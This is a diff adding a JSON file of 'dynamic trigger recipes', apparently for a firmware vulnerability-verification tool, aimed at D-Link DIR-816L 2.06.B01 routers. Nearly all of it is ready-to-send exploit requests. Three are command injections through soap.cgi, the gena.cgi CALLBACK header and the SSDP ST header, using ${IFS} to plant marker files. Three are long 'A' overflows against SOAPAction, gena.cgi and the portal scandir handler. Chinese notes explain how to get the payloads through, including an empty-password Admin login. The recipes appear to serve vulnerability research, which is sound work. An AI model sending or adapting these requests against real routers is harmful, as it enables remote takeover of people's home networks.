@@ -1,0 +1,117 @@
+{
+  "schema": "mango.dynamic-trigger-recipes/1",
+  "target": "DIR-816L 2.06.B01",
+  "recipes": [
+    {
+      "id": "dir816l-206-soap-service-cmd",
+      "cves": ["CVE-2025-9727"],
+      "match": {"handler": "soapcgi_main", "source_param": "service", "sink": "system"},
+      "transport": "http",
+      "request": {
+        "method": "POST",
+        "target": "/soap.cgi?service=;echo${IFS}MANGO_PWNED>mango_pwned;",
+        "headers": {
+          "Content-Type": "text/xml",
+          "SOAPAction": "\"urn:schemas-upnp-org:service:WANIPConnection:1#GetExternalIPAddress\""
+        },
+        "body": "<?xml version=\"1.0\"?><s:Envelope xmlns:s=\"http://schemas.xmlsoap.org/soap/envelope/\"><s:Body><u:GetExternalIPAddress xmlns:u=\"urn:schemas-upnp-org:service:WANIPConnection:1\"/></s:Body></s:Envelope>",
+        "port": 49152
+      },
+      "evidence": {"type": "marker_file", "path": "/var/htdocs/upnp/LAN-1/mango_pwned", "expect": "MANGO_PWNED"},
+      "preconditions": [
+        "service 值内不能出现 '/'，否则 fopen('/var/run/<service>_<pid>.sh') 会失败；用 ${IFS} 代替空格。",
+        "响 500 不代表未触发，命令副作用要去 cwd 的 marker 文件确认。"
+      ]
+    },
+    {
+      "id": "dir816l-206-soapaction-overflow",
+      "cves": ["CVE-2025-13191"],
+      "match": {"handler": "soapcgi_main", "source_param": "SOAPAction", "sink": "sprintf"},
+      "transport": "http",
+      "request": {
+        "method": "POST",
+        "target": "/soap.cgi?service=WANIPConn1",
+        "headers": {
+          "Content-Type": "text/xml",
+          "SOAPAction": "\"urn:schemas-upnp-org:service:WANIPConnection:1#AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\""
+        },
+        "body": "<?xml version=\"1.0\"?><s:Envelope xmlns:s=\"http://schemas.xmlsoap.org/soap/envelope/\"><s:Body><u:GetExternalIPAddress xmlns:u=\"urn:schemas-upnp-org:service:WANIPConnection:1\"/></s:Body></s:Envelope>",
+        "port": 49152
+      },
+      "evidence": {"type": "child_sigsegv"},
+      "preconditions": ["SOAPAction 的 # 后面约 600 个 A；HTTP 可能先返回 500，须看 strace 子进程 SIGSEGV/WCOREDUMP。"]
+    },
+    {
+      "id": "dir816l-206-gena-service-overflow",
+      "cves": ["CVE-2025-13189"],
+      "match": {"handler": "genacgi_main", "source_param": "service", "sink": "sprintf"},
+      "transport": "http",
+      "request": {
+        "method": "UNSUBSCRIBE",
+        "target": "/gena.cgi?service=<600x A>",
+        "headers": {"Host": "192.168.0.1:49152", "SID": "abc"},
+        "port": 49152
+      },
+      "evidence": {"type": "child_sigsegv"},
+      "preconditions": ["service 值 600 个 A；HTTP 先返回 412，立即看 strace child SIGSEGV/core。"]
+    },
+    {
+      "id": "dir816l-206-gena-callback-cmd",
+      "cves": ["CVE-2026-151771"],
+      "match": {"handler": "genacgi_main", "source_param": "CALLBACK", "sink": "system"},
+      "transport": "http",
+      "request": {
+        "method": "SUBSCRIBE",
+        "target": "/gena.cgi?service=WANIPConn1",
+        "headers": {
+          "Host": "192.168.0.1:49152",
+          "CALLBACK": "<http://x;touch${IFS}gena_pwn;#/>",
+          "NT": "upnp:event",
+          "TIMEOUT": "Second-300"
+        },
+        "port": 49152
+      },
+      "evidence": {"type": "marker_file", "path": "/gena_pwn"},
+      "preconditions": ["CALLBACK host 会被写进未加引号的生成 shell 脚本；用第一个 '/' 前的主机位注入；等待 timer 执行后查 marker。"]
+    },
+    {
+      "id": "dir816l-206-scandir-en-overflow",
+      "cves": ["CVE-2025-13190"],
+      "match": {"handler": "scandir_main", "source_param": "en", "sink": "sprintf"},
+      "transport": "http",
+      "request": {
+        "method": "GET",
+        "target": "/portal/__ajax_explorer.sgi?action=mnt&path=/some/path&where=/mount/point&en=<500x A>",
+        "headers": {"Cookie": "uid=<portal_session_uid>"},
+        "port": 80
+      },
+      "evidence": {"type": "child_sigsegv"},
+      "preconditions": [
+        "先 POST /session.cgi（body: REPORT_METHOD=xml&ACTION=login_plaintext&USER=Admin&PASSWD=&CAPTCHA=，带 uid cookie）得到 SUCCESS/AUTHORIZED_GROUP=0。",
+        "uid 来自 WebAccess /dws/api/Login 的 HMAC-MD5 challenge 流程；无 session 时返回 No Authentication!!。",
+        "Authenticated probe 后由 strace 确认 child SIGSEGV/WCOREDUMP。"
+      ]
+    },
+    {
+      "id": "dir816l-206-ssdp-httpst-cmd",
+      "cves": ["CVE-2025-7836"],
+      "match": {"handler": "ssdpcgi_main", "source_param": "HTTP_ST", "sink": "system"},
+      "transport": "udp",
+      "request": {
+        "method": "M-SEARCH",
+        "target": "239.255.255.250:1900",
+        "headers": {
+          "HOST": "239.255.255.250:1900",
+          "MAN": "\"ssdp:discover\"",
+          "MX": "1",
+          "ST": "uuid:;echo${IFS}SSDP_PWNED>/var/run/ssdp_pwn2;#"
+        }
+      },
+      "evidence": {"type": "marker_file", "path": "/var/run/ssdp_pwn2", "expect": "SSDP_PWNED"},
+      "preconditions": [
+        "ST 必须以 uuid: 开头以走 5 个 %s 的格式；HTTP_ST 会作为多余 vararg 进入 lxmldbc_system。",
+        "用 strace 看 httpd 子进程的 /bin/sh -c 命令行确认 HTTP_ST 已拼入。"
+      ]
+    }
+  ]
+}
